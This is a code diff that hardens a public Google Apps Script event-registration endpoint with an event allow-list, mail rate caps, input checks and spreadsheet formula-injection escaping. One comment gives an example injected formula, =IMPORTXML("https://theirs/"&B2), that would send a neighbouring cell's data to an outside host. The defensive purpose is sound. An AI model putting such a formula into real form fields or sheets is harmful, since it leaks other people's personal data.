@@ -58,6 +58,30 @@ var CONFIG = {
      public endpoint cannot be used to flood an inbox. */
   RESEND_COOLDOWN_MIN: 10,
 
+  /* A ticket is e-mailed only for an event named here, spelled as on the
+     events page. Without this list the "event" field is free text that lands
+     in the subject and body of a mail from our own address, to whatever
+     address the sender types. A registration for any other event is not lost:
+     the row is saved, the code is shown on screen, and "Ticket sent" says why
+     no mail went.
+     The events page reads its events from a sheet, so a new one needs no
+     change here: add it to the script property ALLOWED_EVENTS (Project
+     Settings), several separated by |  . */
+  ALLOWED_EVENTS: [
+    'PDM AGM',
+    'Career Growth - UKM',
+    'Pop Up Event: Watsons Brand Launch',
+    'Pop Up Event: Guardian Derma Talk',
+    'Suunto Half Marathon 2026'
+  ],
+
+  /* What a flood can cost the mailbox. An Apps Script web app never learns
+     the caller's address, so a limit per visitor is not possible; these are.
+     Past any of them the registration is still saved and its code shown. */
+  MAIL_DAILY_CAP: 300,          // tickets a day, everybody together
+  MAIL_PER_EMAIL_HOURLY: 5,     // tickets an hour to one address
+  MAIL_KEEP: 20,                // of Google's daily quota, left for the owner
+
   QR_PROVIDER: 'quickchart',   // 'quickchart' | 'none'
   QR_SIZE: 320,
 
@@ -306,8 +330,8 @@ function plainText(t) {
  * REGISTER_ENDPOINT in events/index.html.
  *
  * "Anyone" means anyone: this URL is in the page source, so treat it as
- * public. It only ever appends a row and sends one email, it returns nothing
- * about anybody else, and the guards below cap what a flood can cost.
+ * public. It only ever appends a row and sends at most one email, it returns
+ * nothing about anybody else, and mailRefusal caps what a flood can cost.
  */
 function doPost(e) {
   var email = '', event = '';
@@ -325,7 +349,12 @@ function doPost(e) {
        answer. Now there is one. */
     if (!name || name.length > 120)      return logged('REJECTED', email, event, 'bad name');
     if (!isEmail(email))                 return logged('REJECTED', email, event, 'bad email');
-    if (phone.replace(/\D/g, '').length < 9) return logged('REJECTED', email, event, 'bad phone');
+    if (email.length > 160)              return logged('REJECTED', '', event, 'bad email');
+    if (!event || event.length > 120)    return logged('REJECTED', email, '', 'bad event');
+    /* The name is read out in the mail: a web address in it is an advert. */
+    if (/:\/\/|www\./i.test(name))       return logged('REJECTED', email, event, 'bad name');
+    if (phone.length > 40 || phone.replace(/\D/g, '').length < 9)
+      return logged('REJECTED', email, event, 'bad phone');
     if (body.consent !== true)           return logged('REJECTED', email, event, 'consent not ticked');
 
     /* Client-side validation is a courtesy to the visitor, not a control:
@@ -367,12 +396,18 @@ function doPost(e) {
                Rate-limited to once every RESEND_COOLDOWN_MIN, because this
                endpoint is public and without a limit anyone could use it to
                post the same address repeatedly and fill a stranger's inbox.
-               Under the limit they still get the code on screen. */
+               Under the limit nothing new is sent. */
             var mins = (lastSent instanceof Date)
               ? (Date.now() - lastSent.getTime()) / 60000 : 1e9;
 
+            var noResend = mailRefusal(email, event);
+            if (noResend) {
+              logRow('DUPLICATE', email, event, 'already had ' + existing + ', not sent again: ' + noResend);
+              return reply({ ok: true, duplicate: true, resent: false });
+            }
             if (mins >= CONFIG.RESEND_COOLDOWN_MIN) {
               try {
+                countMail(email);
                 sendTicket({ to: email,
                              name: String(rows[i][at(CONFIG.FIELDS.name)] || 'there'),
                              event: event || 'Facerinna event', code: existing });
@@ -406,10 +441,10 @@ function doPost(e) {
       var row = new Array(headers.length).fill('');
       var put = function (header, value) { var c = at(header); if (c > -1) row[c] = value; };
       put('Timestamp', new Date());
-      put(CONFIG.FIELDS.name,  name);
-      put(CONFIG.FIELDS.email, email);
-      put(CONFIG.FIELDS.phone, phone);
-      put(CONFIG.FIELDS.event, event);
+      put(CONFIG.FIELDS.name,  sanitizeForSheet(name));
+      put(CONFIG.FIELDS.email, sanitizeForSheet(email));
+      put(CONFIG.FIELDS.phone, sanitizeForSheet(phone));
+      put(CONFIG.FIELDS.event, sanitizeForSheet(event));
       put(CONFIG.OUT.ticket,   code);
       /* NOT appendRow. It writes below getLastRow(), which is the last row
          used ANYWHERE on the sheet -- a note somebody types in row 500, or a
@@ -423,17 +458,24 @@ function doPost(e) {
       /* Belt as well as braces. The column format above covers rows added
          later, but a sheet set up before that change, or a column somebody
          reformatted, would still swallow the leading zero. Writing the cell
-         as text here does not depend on either. */
+         as text here does not depend on either. In a text cell a leading
+         = or + stays what was typed, so nothing is put in front of it. */
       var phoneCol = at(CONFIG.FIELDS.phone);
       if (phoneCol > -1) {
         sheet.getRange(written, phoneCol + 1).setNumberFormat('@').setValue(phone);
       }
 
-      /* The ticket code goes back either way. If the email fails the visitor
-         still has something to show at the door, and the sheet records that
-         the email did not go. */
-      try {
-        sendTicket({ to: email, name: name, event: event || 'Facerinna event', code: code });
+      /* The ticket code goes back either way. If no email goes, or it fails,
+         the visitor still has something to show at the door, the page says so
+         (mailed: false), and the sheet records why. */
+      var refused = mailRefusal(email, event), mailed = false;
+      if (refused) {
+        var rc = at(CONFIG.OUT.sentAt);
+        if (rc > -1) sheet.getRange(written, rc + 1).setValue('NOT SENT: ' + refused);
+      } else try {
+        countMail(email);
+        sendTicket({ to: email, name: name, event: event, code: code });
+        mailed = true;
         var sentCol = at(CONFIG.OUT.sentAt);
         if (sentCol > -1) sheet.getRange(written, sentCol + 1).setValue(new Date());
       } catch (mailErr) {
@@ -442,8 +484,8 @@ function doPost(e) {
         if (sc > -1) sheet.getRange(written, sc + 1).setValue('EMAIL FAILED: ' + mailErr);
       }
 
-      logRow('OK', email, event, 'row ' + written + ', ' + code);
-      return reply({ ok: true, code: code });
+      logRow('OK', email, event, 'row ' + written + ', ' + code + (refused ? ', no mail: ' + refused : ''));
+      return reply({ ok: true, code: code, mailed: mailed });
     } finally {
       lock.releaseLock();
     }
@@ -468,7 +510,9 @@ function logRow(outcome, email, event, note) {
          .setValues([['When', 'Outcome', 'Email', 'Event', 'Note']]);
       log.setFrozenRows(1);
     }
-    log.appendRow([new Date(), outcome, email, event, note]);
+    log.appendRow([new Date(), outcome].concat([email, event, note].map(function (v) {
+      return sanitizeForSheet(String(v == null ? '' : v).slice(0, 300));
+    })));
     var n = log.getLastRow();
     if (n > 2001) log.deleteRows(2, n - 2001);
   } catch (err) {
@@ -494,6 +538,43 @@ function reply(obj) {
 /** So opening the /exec URL in a browser says something useful. */
 function doGet() {
   return reply({ ok: true, service: 'Facerinna event registration' });
+}
+
+// ------------------------------------------------- what may be e-mailed
+
+/** Event names that get a ticket by mail: CONFIG, plus the script property. */
+function allowedEvents() {
+  var more = PropertiesService.getScriptProperties().getProperty('ALLOWED_EVENTS') || '';
+  return CONFIG.ALLOWED_EVENTS.concat(more.split('|'))
+    .map(function (v) { return String(v).trim(); })
+    .filter(function (v) { return v; });
+}
+
+function mailHourKey(email) { return 'evreg_hr_' + email.toLowerCase(); }
+
+/* The day's count is a script property, not the cache: the cache forgets
+   after six hours at most. */
+function mailToday() {
+  var day = Utilities.formatDate(new Date(), 'Asia/Kuala_Lumpur', 'yyyy-MM-dd');
+  var kept = String(PropertiesService.getScriptProperties().getProperty('MAIL_TODAY') || '').split(' ');
+  return { day: day, n: kept[0] === day ? Number(kept[1]) || 0 : 0 };
+}
+
+/** Why this ticket may not be e-mailed, or '' when it may. */
+function mailRefusal(email, event) {
+  if (allowedEvents().indexOf(event) === -1) return 'event not in ALLOWED_EVENTS';
+  if (mailToday().n >= CONFIG.MAIL_DAILY_CAP) return 'daily cap reached';
+  if (MailApp.getRemainingDailyQuota() <= CONFIG.MAIL_KEEP) return 'mail quota nearly used up';
+  if (Number(CacheService.getScriptCache().get(mailHourKey(email)) || 0) >= CONFIG.MAIL_PER_EMAIL_HOURLY)
+    return 'too many to this address in an hour';
+  return '';
+}
+
+/** Counts a ticket about to be sent. Call it with the script lock held. */
+function countMail(email) {
+  var t = mailToday(), cache = CacheService.getScriptCache(), key = mailHourKey(email);
+  PropertiesService.getScriptProperties().setProperty('MAIL_TODAY', t.day + ' ' + (t.n + 1));
+  cache.put(key, String(Number(cache.get(key) || 0) + 1), 3600);
 }
 
 // ------------------------------------------------------------- check-in
@@ -552,6 +633,17 @@ function isEmail(v) {
   return /^[^\s@]+@[^\s@]+\.[^\s@]{2,}$/.test(String(v || '').trim());
 }
 
+/**
+ * A cell that starts with = + - or @ is a formula, also when a script writes
+ * it. These rows carry what a stranger typed into a public form, and
+ * =IMPORTXML("https://theirs/"&B2) as a name would hand them the row beside
+ * it. A leading apostrophe makes the cell plain text and is not shown.
+ */
+function sanitizeForSheet(v) {
+  var s = String(v == null ? '' : v);
+  return /^[=+\-@\t\r\n]/.test(s) ? "'" + s : s;
+}
+
 function escapeHtml(v) {
   return String(v == null ? '' : v)
     .replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;')
@@ -599,6 +691,13 @@ function compactRows() {
   }
 
   sheet.getRange(2, 1, last - 1, head.length).clearContent();
+  /* Read back, a cell has lost the apostrophe that kept it text. The phone
+     column needs none: it is pinned to text. */
+  var phoneCol = head.indexOf(CONFIG.FIELDS.phone);
+  if (phoneCol > -1) sheet.getRange(2, phoneCol + 1, last - 1, 1).setNumberFormat('@');
+  keep = keep.map(function (row) {
+    return row.map(function (v, i) { return typeof v === 'string' && i !== phoneCol ? sanitizeForSheet(v) : v; });
+  });
   if (keep.length) sheet.getRange(2, 1, keep.length, head.length).setValues(keep);
 
   return 'Compacted ' + keep.length + ' registration(s) to rows 2-' + (keep.length + 1) + '.' +
